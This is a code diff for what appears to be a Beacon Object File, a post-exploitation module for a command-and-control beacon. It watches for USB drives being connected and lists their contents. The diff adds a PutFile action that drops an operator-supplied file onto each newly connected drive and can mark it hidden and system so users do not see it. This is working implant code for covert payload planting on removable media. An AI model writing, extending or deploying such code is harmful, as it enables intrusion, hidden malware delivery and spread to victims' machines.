@@ -5,9 +5,16 @@
 
 /*
     Global variables
-*/ 
-int g_action = 0; 
+*/
 
+#define ACTION_LIST 0x01
+#define ACTION_PUT  0x02
+
+int   g_action          = 0;
+char *g_fileName        = NULL;
+char *g_fileContents    = NULL;
+int   g_fileContentsLen = 0;
+int   g_hidden          = 0;
 
 /* 
     Retrieve drive letter
@@ -70,6 +77,39 @@ VOID ParseDevicePath(LPCWSTR devicePath, PWORD vid, PWORD pid) {
         }
         *pid = v;
     }
+}
+
+/*
+    Retrieve human-readable type of connected USB device
+*/
+VOID GetDeviceDescription(LPCWSTR symLink, LPSTR descOut, DWORD maxLen) {
+    // Strip "\\?\" prefix
+    LPCWSTR src = (symLink[0]==L'\\' && symLink[1]==L'\\' && symLink[2]==L'?' && symLink[3]==L'\\') ? symLink + 4 : symLink;
+
+    WCHAR instanceId[MAX_PATH];
+    DWORD j = 0;
+    while (src[j] && j < MAX_PATH - 1) {
+        if (src[j] == L'#' && src[j+1] == L'{') break;
+        instanceId[j] = (src[j] == L'#') ? L'\\' : src[j];
+        j++;
+    }
+    instanceId[j] = L'\0';
+
+    DEVINST devInst;
+    if (CFGMGR32$CM_Locate_DevNodeW(&devInst, instanceId, CM_LOCATE_DEVNODE_NORMAL) != CR_SUCCESS) {
+        descOut[0] = '\0';
+        return;
+    }
+
+    WCHAR descW[MAX_PATH];
+    ULONG len = sizeof(descW);
+    if (CFGMGR32$CM_Get_DevNode_Registry_PropertyW(devInst, CM_DRP_DEVICEDESC, NULL, descW, &len, 0) != CR_SUCCESS) {
+        descOut[0] = '\0';
+        return;
+    }
+
+    KERNEL32$WideCharToMultiByte(CP_UTF8, 0, descW, -1, descOut, maxLen - 1, NULL, NULL);
+    descOut[maxLen - 1] = '\0';
 }
 
 /* 
@@ -136,36 +176,29 @@ VOID PrintVolumeContents(LPCSTR path) {
 }
 
 /*
-    Retrieve human-readable type of connected USB device
+    Write file to USB drive
 */
-VOID GetDeviceDescription(LPCWSTR symLink, LPSTR descOut, DWORD maxLen) {
-    // Strip "\\?\" prefix
-    LPCWSTR src = (symLink[0]==L'\\' && symLink[1]==L'\\' && symLink[2]==L'?' && symLink[3]==L'\\') ? symLink + 4 : symLink;
+VOID PutFile(LPCSTR rootPath, LPCSTR fileName, char *contents, int contentsLen, int hidden) {
+    CHAR fullPath[MAX_PATH];
+    INT i = 0, j = 0;
+    while (rootPath[i] && i < MAX_PATH - 1) { fullPath[i] = rootPath[i]; i++; }
+    while (fileName[j]  && i < MAX_PATH - 1) { fullPath[i++] = fileName[j++]; }
+    fullPath[i] = '\0';
 
-    WCHAR instanceId[MAX_PATH];
-    DWORD j = 0;
-    while (src[j] && j < MAX_PATH - 1) {
-        if (src[j] == L'#' && src[j+1] == L'{') break;
-        instanceId[j] = (src[j] == L'#') ? L'\\' : src[j];
-        j++;
-    }
-    instanceId[j] = L'\0';
-
-    DEVINST devInst;
-    if (CFGMGR32$CM_Locate_DevNodeW(&devInst, instanceId, CM_LOCATE_DEVNODE_NORMAL) != CR_SUCCESS) {
-        descOut[0] = '\0';
+    HANDLE hFile = KERNEL32$CreateFileA(fullPath, GENERIC_WRITE, 0, NULL, CREATE_NEW, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] Failed to create file: %s (error: %lu)\n", fullPath, KERNEL32$GetLastError());
         return;
     }
 
-    WCHAR descW[MAX_PATH];
-    ULONG len = sizeof(descW);
-    if (CFGMGR32$CM_Get_DevNode_Registry_PropertyW(devInst, CM_DRP_DEVICEDESC, NULL, descW, &len, 0) != CR_SUCCESS) {
-        descOut[0] = '\0';
-        return;
-    }
+    DWORD written = 0;
+    KERNEL32$WriteFile(hFile, contents, (DWORD)contentsLen, &written, NULL);
+    KERNEL32$CloseHandle(hFile);
 
-    KERNEL32$WideCharToMultiByte(CP_UTF8, 0, descW, -1, descOut, maxLen - 1, NULL, NULL);
-    descOut[maxLen - 1] = '\0';
+    if (hidden)
+        KERNEL32$SetFileAttributesA(fullPath, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
+
+    BeaconPrintf(CALLBACK_OUTPUT, "[+] File dropped: %s (%lu bytes)\n", fullPath, written);
 }
 
 /*
@@ -217,8 +250,14 @@ DWORD CALLBACK VolumeNotifyCallback(HCMNOTIFICATION hNotify, PVOID context, CM_N
     KERNEL32$GetVolumeInformationA(rootPath, volumeName, MAX_PATH, NULL, NULL, NULL, NULL, 0);
     BeaconPrintf(CALLBACK_OUTPUT, "[+] USB Volume Connected:\n\tDrive Letter : %c:\\\n\tVolume Name  : %s\n", driveLetter, volumeName);
     
-    // Action = 1: List drive directory contents
-    if(g_action == 1 ){
+    // Action: Upload file to the connected drive
+    if(g_action & ACTION_PUT){
+        BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Action: Creating file %s in %s\n", g_fileName, rootPath); 
+        PutFile(rootPath, g_fileName, g_fileContents, g_fileContentsLen, g_hidden);
+    }
+    
+    // Action: List drive directory contents
+    if(g_action & ACTION_LIST ){
         BeaconPrintf(CALLBACK_OUTPUT, "\n[*] Action: Listing files and directories in %s\n", rootPath); 
         PrintVolumeContents(rootPath); 
     } 
@@ -237,6 +276,9 @@ VOID go(char* args, int argc) {
 
     BeaconDataParse(&parser, args, argc); 
     g_action = BeaconDataInt(&parser); 
+    g_fileName = BeaconDataExtract(&parser, NULL); 
+    g_fileContents = BeaconDataExtract(&parser, &g_fileContentsLen);
+    g_hidden = BeaconDataInt(&parser); 
 
     // Register notification handler for generic USB devices
     CM_NOTIFY_FILTER usbFilter;
